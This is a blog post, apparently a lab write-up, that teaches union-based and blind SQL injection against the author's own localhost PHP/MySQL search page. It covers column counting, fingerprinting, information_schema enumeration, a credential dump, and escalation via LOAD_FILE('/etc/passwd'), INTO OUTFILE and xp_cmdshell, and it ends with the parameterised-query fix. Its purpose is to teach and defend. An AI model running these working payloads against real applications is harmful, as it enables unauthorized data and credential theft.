@@ -1,0 +1,255 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SQL injection by hand: from a single quote to dumping the database | Irakli Zurashvili</title>
+<meta name="description" content="I built a tiny vulnerable PHP + MySQL search page so I could watch the backend query change at every step of a union-based SQL injection — detect, count columns, fingerprint, read information_schema, dump credentials — then the blind variants for when nothing is reflected, and the one-line fix.">
+<meta name="author" content="Irakli Zurashvili">
+<meta name="color-scheme" content="light dark">
+<meta property="og:title" content="SQL injection by hand: from a single quote to dumping the database">
+<meta property="og:description" content="I built a tiny vulnerable PHP + MySQL search page so I could watch the backend query change at every step of a union-based SQL injection — detect, count columns, fingerprint, read information_schema, dump credentials — then the blind variants for when nothing is reflected, and the one-line fix.">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="Irakli Zurashvili">
+<meta name="twitter:card" content="summary">
+<link rel="canonical" href="https://iraklizurashvili.github.io/posts/sqli-by-hand/"><meta property="og:url" content="https://iraklizurashvili.github.io/posts/sqli-by-hand/">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Atkinson+Hyperlegible+Mono:wght@400;600&family=Atkinson+Hyperlegible+Next:ital,wght@0,400;0,600;0,800;1,400&display=swap">
+<link rel="stylesheet" href="../../assets/style.css?v=c6940c4a">
+<link rel="icon" href="../../assets/favicon.svg" type="image/svg+xml">
+<link rel="alternate" type="application/rss+xml" title="Irakli Zurashvili" href="../../feed.xml">
+
+</head>
+<body class="page-post">
+<a class="skip" href="#main">Skip to content</a>
+<header class="bar">
+  <a class="wordmark" href="../../">Irakli Zurashvili</a>
+  <nav aria-label="Site">
+    <a href="../../">Notes</a>
+    <a href="../../about/">About</a>
+    <a href="../../feed.xml">RSS</a>
+  </nav>
+</header>
+<main id="main">
+
+<article class="post">
+  <header class="post-head t-http">
+    <div class="post-head-inner">
+      <p class="crumb"><a href="../../tracks/cwes/">HTB Certified Web Exploitation Specialist</a> <span aria-hidden="true">/</span> <a href="../../?filter=topic%20%3D%3D%20%22web%22">Web</a></p>
+      
+      <h1>SQL injection by hand: from a single quote to dumping the database</h1>
+      <p class="summary">I built a tiny vulnerable PHP + MySQL search page so I could watch the backend query change at every step of a union-based SQL injection — detect, count columns, fingerprint, read information_schema, dump credentials — then the blind variants for when nothing is reflected, and the one-line fix.</p>
+      <dl class="facts"><div><dt>Track</dt><dd><a href="../../tracks/cwes/">CWES</a>, 1 of 1</dd></div><div><dt>Platform</dt><dd>Lab</dd></div><div><dt>Published</dt><dd><time datetime="2026-12-09">9 December 2026</time></dd></div><div><dt>Reading time</dt><dd>9 min</dd></div></dl>
+    </div>
+  </header>
+  <div class="post-body has-toc">
+    
+    <nav class="toc" aria-labelledby="toc-title"><h2 id="toc-title">On this page</h2><ol><li><a href="#why-i-built-a-target-instead-of-memorising-payloads">Why I built a target instead of memorising payloads</a></li><li><a href="#the-target">The target</a></li><li><a href="#step-1-prove-the-injection-with-one-character">Step 1 — prove the injection with one character</a></li><li><a href="#step-2-decide-how-the-answer-gets-back-to-me">Step 2 — decide how the answer gets back to me</a></li><li><a href="#step-3-count-the-columns">Step 3 — count the columns</a></li><li><a href="#step-4-fingerprint-the-database">Step 4 — fingerprint the database</a></li><li><a href="#step-5-walk-information-schema">Step 5 — walk information_schema</a></li><li><a href="#step-6-dump-the-credentials">Step 6 — dump the credentials</a></li><li><a href="#when-the-page-shows-nothing-blind-injection">When the page shows nothing: blind injection</a></li><li><a href="#how-far-this-goes">How far this goes</a></li><li><a href="#the-fix-is-older-than-the-bug">The fix is older than the bug</a></li><li><a href="#what-building-the-lab-actually-changed">What building the lab actually changed</a></li><li><a href="#references">References</a></li></ol></nav>
+    <div class="prose">
+<h2 id="why-i-built-a-target-instead-of-memorising-payloads">Why I built a target instead of memorising payloads</h2>
+<p>For a long time SQL injection lived in my notes as a list of payloads I half-trusted: paste a
+quote, paste <code>ORDER BY</code>, paste a <code>UNION SELECT</code>, hope. That works until the target doesn't look
+exactly like the cheat sheet, and then I was stuck because I didn't actually know <em>why</em> any of it
+worked.</p>
+<p>So I did the boring thing and stood up my own target: a ten-line PHP search page over a local
+MySQL database, running on <code>127.0.0.1</code>. Everything below is me attacking a box on my own machine,
+with the backend source open in a second window so I could see the query the database actually
+received at every step. That turned a pile of payloads into one idea I can now reason from.</p>
+<aside class="callout callout-warning">
+<p class="callout-title">Scope</p>
+<p>This is a lab I own, on localhost. SQL injection against an application you don't have written
+permission to test is a crime, not a flex. The point here is the mechanism, not the target.</p>
+</aside>
+<h2 id="the-target">The target</h2>
+<p>The vulnerable half is one line. A product search reads <code>q</code> from the query string and drops it
+straight into a SQL statement:</p>
+<div class="hl"><pre><span></span><code><span class="x">// search.php — the bug is the concatenation, nothing else</span>
+<span class="x">$q = $_GET['q'];</span>
+<span class="x">$sql = "SELECT name, price FROM products WHERE name LIKE '%$q%'";</span>
+<span class="x">$rows = $mysqli-&gt;query($sql);</span>
+</code></pre></div>
+
+<p>With <code>?q=cable</code>, the database receives:</p>
+<div class="hl"><pre><span></span><code><span class="k">SELECT</span><span class="w"> </span><span class="n">name</span><span class="p">,</span><span class="w"> </span><span class="n">price</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">products</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">name</span><span class="w"> </span><span class="k">LIKE</span><span class="w"> </span><span class="s1">'%cable%'</span>
+</code></pre></div>
+
+<p>My input is sitting <em>inside a quoted string</em>. The entire attack is about climbing out of those
+single quotes and having the rest of my text read as SQL instead of data. Once I can do that, I'm
+not searching products any more — I'm writing the query.</p>
+<h2 id="step-1-prove-the-injection-with-one-character">Step 1 — prove the injection with one character</h2>
+<p>The first payload is a single quote:</p>
+<div class="hl"><pre><span></span><code>?q='
+</code></pre></div>
+
+<p>The page throws a 500 and a MySQL syntax error. That makes sense if I picture what the server
+built:</p>
+<div class="hl"><pre><span></span><code><span class="p">...</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">name</span><span class="w"> </span><span class="k">LIKE</span><span class="w"> </span><span class="s1">'%'</span><span class="o">%</span><span class="s1">'      -- my quote closed the string early; the trailing %'</span><span class="w"> </span><span class="k">is</span><span class="w"> </span><span class="n">now</span><span class="w"> </span><span class="n">garbage</span>
+</code></pre></div>
+
+<p>An unbalanced quote broke the statement. To confirm it's me and not a coincidence, I <em>balance</em> it:</p>
+<div class="hl"><pre><span></span><code>?q=''
+</code></pre></div>
+
+<p>Now the error is gone and the page renders normally. One quote breaks it, two fix it — that is the
+tell. My input is being parsed as part of the query, which is the whole ballgame.</p>
+<p>The next job is to neutralise everything in the original statement that comes <em>after</em> my injection
+point (here, the closing <code>%'</code>). A comment does that:</p>
+<div class="hl"><pre><span></span><code>?q=xyz' -- -
+</code></pre></div>
+
+<p>MySQL treats <code>--</code> (two dashes <strong>and a space</strong>) as the start of a comment, so the rest of the line
+is ignored. I write it as <code>-- -</code> with a trailing character because a bare <code>--</code> with nothing after
+the space sometimes gets trimmed in transit; the extra <code>-</code> keeps the space alive. The server now
+runs:</p>
+<div class="hl"><pre><span></span><code><span class="k">SELECT</span><span class="w"> </span><span class="n">name</span><span class="p">,</span><span class="w"> </span><span class="n">price</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">products</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">name</span><span class="w"> </span><span class="k">LIKE</span><span class="w"> </span><span class="s1">'%xyz'</span><span class="w">      </span><span class="p">(</span><span class="n">everything</span><span class="w"> </span><span class="k">after</span><span class="w"> </span><span class="k">is</span><span class="w"> </span><span class="n">commented</span><span class="w"> </span><span class="k">out</span><span class="p">)</span>
+</code></pre></div>
+
+<p>Clean execution, no error. I've got a stable injection point.</p>
+<h2 id="step-2-decide-how-the-answer-gets-back-to-me">Step 2 — decide how the answer gets back to me</h2>
+<p>Before reaching for <code>UNION</code>, I need to know whether this page will <em>show</em> me query output at all.
+That split decides everything that follows:</p>
+<ul>
+<li><strong>In-band</strong> — the page reflects query results on screen. I can pull data out directly.</li>
+<li><strong>Blind</strong> — the page never prints my data, but it behaves differently for a true vs a false
+  condition (different content, or a measurable delay). I recover data one yes/no answer at a time.</li>
+</ul>
+<p>This search page prints rows, so it's in-band and <code>UNION</code> is on the table. I'll cover the blind
+path later, because most real targets I've since practised on are blind, and treating a blind
+target like an in-band one is the fastest way to waste an afternoon.</p>
+<h2 id="step-3-count-the-columns">Step 3 — count the columns</h2>
+<p><code>UNION SELECT</code> welds a second query onto the first, and SQL only allows that when <strong>both queries
+return the same number of columns</strong>. So before I can union anything, I need the column count. I
+ask the database to sort by a column number that climbs until it complains:</p>
+<div class="hl"><pre><span></span><code>?q=xyz' ORDER BY 1-- -      → ok
+?q=xyz' ORDER BY 2-- -      → ok
+?q=xyz' ORDER BY 3-- -      → error: Unknown column '3' in 'order clause'
+</code></pre></div>
+
+<p>It's happy ordering by 1 and 2 and fails at 3, so the query has <strong>two columns</strong>. That matches the
+source (<code>name, price</code>), which is a nice confirmation that I'm reasoning about the real statement
+and not guessing.</p>
+<p>Now the union lines up:</p>
+<div class="hl"><pre><span></span><code>?q=xyz' UNION SELECT 1,2-- -
+</code></pre></div>
+
+<p>The page shows a row where the name is <code>1</code> and the price is <code>2</code>. Those literals are proof the union
+executed, and they tell me <em>which</em> columns actually render on the page — both, here. Those are the
+slots I'll drop real data into.</p>
+<h2 id="step-4-fingerprint-the-database">Step 4 — fingerprint the database</h2>
+<p>Syntax diverges between engines (MySQL, PostgreSQL, MSSQL, Oracle all differ on string joins,
+comments and system tables), so I confirm what I'm talking to before going further. MySQL exposes
+everything I need through built-in functions:</p>
+<div class="hl"><pre><span></span><code>?q=xyz' UNION SELECT @@version, database()-- -
+</code></pre></div>
+
+<p>The page comes back with something like <code>8.0.36-0ubuntu0.1</code> and <code>shop</code>. I now know it's MySQL 8
+and the current database is <code>shop</code>. From here the rest is just reading the database's own catalogue.</p>
+<h2 id="step-5-walk-information-schema">Step 5 — walk <code>information_schema</code></h2>
+<p>Every MySQL instance describes itself in the <code>information_schema</code> database. I don't have to guess
+table or column names — I can ask. First, the tables in my current database:</p>
+<div class="hl"><pre><span></span><code>?q=xyz' UNION SELECT table_name, 2 FROM information_schema.tables WHERE table_schema='shop'-- -
+</code></pre></div>
+
+<p>That lists <code>products</code> and — the interesting one — <code>users</code>. Now the columns in <code>users</code>:</p>
+<div class="hl"><pre><span></span><code>?q=xyz' UNION SELECT column_name, 2 FROM information_schema.columns
+        WHERE table_schema='shop' AND table_name='users'-- -
+</code></pre></div>
+
+<p>Back come <code>id</code>, <code>username</code>, <code>password</code>. At this point the search page has told me the exact shape
+of a table it was never meant to reveal.</p>
+<h2 id="step-6-dump-the-credentials">Step 6 — dump the credentials</h2>
+<p>I only have two columns to work with, so I stitch two fields into one with <code>CONCAT</code>, using a hex
+separator (<code>0x3a</code> is a colon) to dodge any quoting issues:</p>
+<div class="hl"><pre><span></span><code>?q=xyz' UNION SELECT CONCAT(username, 0x3a, password), 2 FROM users-- -
+</code></pre></div>
+
+<p>The page lists <code>admin:5f4dcc3b5aa765d61d8327deb882cf99</code>, one row per user. To pull <em>every</em> row in a
+single request instead of fighting a one-row-per-page limit, MySQL's <code>GROUP_CONCAT</code> collapses them:</p>
+<div class="hl"><pre><span></span><code>?q=xyz' UNION SELECT GROUP_CONCAT(username, 0x3a, password SEPARATOR 0x0a), 2 FROM users-- -
+</code></pre></div>
+
+<p>That hash is unsalted MD5 for <code>password</code> — straight into <code>hashcat -m 0</code> and it falls in
+milliseconds, which is a second finding in itself (no salt, fast algorithm). From a product search
+box I now have the admin's credentials. That's the whole arc: one unescaped quote to the full user
+table.</p>
+<h2 id="when-the-page-shows-nothing-blind-injection">When the page shows nothing: blind injection</h2>
+<p>Swap the search page for a login form that just says "welcome" or "invalid" and the union trick
+dies — there's no column on screen to print into. The injection can still be there; I just have to
+read it through the one bit the app <em>does</em> leak.</p>
+<p><strong>Boolean-based</strong> turns the page's two states into a yes/no oracle. I ask the database a question
+and watch which message comes back:</p>
+<div class="hl"><pre><span></span><code>' AND (SELECT SUBSTRING(database(),1,1)) = 's'-- -      → "welcome"  (true: first letter is 's')
+' AND (SELECT SUBSTRING(database(),1,1)) = 'x'-- -      → "invalid"  (false)
+</code></pre></div>
+
+<p>Binary-searching with <code>ASCII()</code> and <code>&gt;</code> recovers each character in about seven requests instead of
+twenty-six, and from there it's the same <code>information_schema</code> walk — just answered one character at
+a time. It's slow by hand, which is exactly where a script earns its place.</p>
+<p><strong>Time-based</strong> is the last resort: the page looks identical whatever I send, so I make a <em>true</em>
+condition cost time and measure the clock:</p>
+<div class="hl"><pre><span></span><code>' AND IF( (SELECT SUBSTRING(database(),1,1))='s', SLEEP(3), 0)-- -
+</code></pre></div>
+
+<p>A three-second delay means the condition was true. Same idea as boolean, read through latency
+instead of content. (MSSQL spells the delay <code>WAITFOR DELAY '0:0:3'</code>; PostgreSQL uses <code>pg_sleep(3)</code>
+— another reason fingerprinting first matters.)</p>
+<h2 id="how-far-this-goes">How far this goes</h2>
+<p>Reading the user table is usually plenty to justify the finding, but SQLi isn't always confined to
+the database. With the right privileges a MySQL injection can read local files
+(<code>LOAD_FILE('/etc/passwd')</code>) or write one into the web root with <code>INTO OUTFILE</code> — and if that file
+is a script in a directory the server will execute, the database hands you code execution on the
+host. On MSSQL the equivalent is re-enabling <code>xp_cmdshell</code> and running OS commands directly, if the
+database login is <code>sysadmin</code>. I'm deliberately not pasting a working web-shell here, but the point
+is the escalation ladder: <em>leak data → read files → write files → run commands</em>, each rung gated by
+a specific privilege (<code>FILE</code>, a writable path, <code>sysadmin</code>). Knowing which rung you're on tells you
+what to try next and what to flag as the real impact.</p>
+<h2 id="the-fix-is-older-than-the-bug">The fix is older than the bug</h2>
+<p>Every payload above exploits the same mistake: my input was <em>concatenated into the query as text</em>.
+Parameterised queries close the entire class in one move by sending the SQL structure and the data
+on separate channels, so user input can never be parsed as SQL:</p>
+<div class="hl"><pre><span></span><code><span class="x">// the data is bound, never glued into the statement</span>
+<span class="x">$stmt = $mysqli-&gt;prepare("SELECT name, price FROM products WHERE name LIKE CONCAT('%', ?, '%')");</span>
+<span class="x">$stmt-&gt;bind_param("s", $_GET['q']);</span>
+<span class="x">$stmt-&gt;execute();</span>
+</code></pre></div>
+
+<p>Now a quote in <code>q</code> is just a quote in a product name. A few things that are <em>not</em> a substitute for
+this, in case anyone is tempted:</p>
+<ul>
+<li><strong>Escaping or blocklisting quotes</strong> — brittle, and bypassable with encodings and alternate syntax.</li>
+<li><strong>A WAF</strong> — useful depth, but it filters payloads it recognises; it doesn't fix the query.</li>
+<li><strong>Least privilege still matters as a second layer.</strong> The lab's web user had <code>FILE</code> and full
+  schema access it never needed. Strip those and even a successful injection reads far less, and the
+  file-write-to-shell path closes.</li>
+</ul>
+<h2 id="what-building-the-lab-actually-changed">What building the lab actually changed</h2>
+<p>The payloads didn't change — they're the same lines that were in my notes. What changed is that I
+can now look at a broken page, picture the statement the server assembled, and <em>derive</em> the next
+step instead of reaching for the nearest snippet. That's the difference between knowing a trick and
+understanding the bug, and it's the reason I'll build the ugly little target first every time from
+now on.</p>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://portswigger.net/web-security/sql-injection" rel="noopener">PortSwigger Web Security Academy — SQL injection</a></li>
+<li><a href="https://owasp.org/www-community/attacks/SQL_Injection" rel="noopener">OWASP — SQL Injection</a></li>
+<li><a href="https://cheatsheetseries.owasp.org/cheatsheets/Query_Parameterization_Cheat_Sheet.html" rel="noopener">OWASP — Query Parameterization Cheat Sheet</a></li>
+<li><a href="https://dev.mysql.com/doc/refman/8.0/en/information-schema.html" rel="noopener">MySQL manual — <code>information_schema</code></a></li>
+</ul>
+    </div>
+  </div>
+  <footer class="post-foot">
+    
+    <ul class="tags" aria-label="Tags"><li><a href="../../?filter=tag%20%3D%3D%20%22sqli%22">sqli</a></li><li><a href="../../?filter=tag%20%3D%3D%20%22web%22">web</a></li><li><a href="../../?filter=tag%20%3D%3D%20%22mysql%22">mysql</a></li><li><a href="../../?filter=tag%20%3D%3D%20%22union%22">union</a></li><li><a href="../../?filter=tag%20%3D%3D%20%22blind%22">blind</a></li><li><a href="../../?filter=tag%20%3D%3D%20%22burp%22">burp</a></li></ul>
+    
+  </footer>
+</article>
+
+</main>
+<footer class="foot">
+  <p>Written from my own lab notes. Everything here was done on training platforms or systems I own.</p>
+  <ul class="foot-links"><li><a href="https://github.com/iraklizurashvili" rel="me noopener">GitHub</a></li></ul>
+</footer>
+<script src="../../assets/site.js?v=c6940c4a" defer></script>
+</body>
+</html>
